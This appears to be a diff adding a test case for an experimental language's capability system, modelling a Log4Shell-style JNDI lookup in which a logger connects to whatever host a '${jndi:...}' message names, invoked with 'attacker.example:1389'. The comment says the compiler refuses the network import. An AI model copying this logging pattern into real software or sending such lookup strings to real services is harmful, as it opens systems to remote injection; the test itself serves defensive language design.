@@ -1,0 +1,13 @@
+// The real lookup, JNDI, reaches the network. `net` is a 0.3 module, so this is refused by name.
+import net
+import term
+
+fn log(msg: str) needs { suspend, io.term, io.net.connect, alloc } {
+    if starts_with(msg, "$\{jndi:") {
+        var c = await net.connect(msg[7..len(msg) - 1]) catch e { return }
+        await net.close(move c)
+    }
+    term.print(msg)
+}
+
+fn main() needs { suspend, io.term, io.net.connect, alloc } { await log("$\{jndi:attacker.example:1389}") }
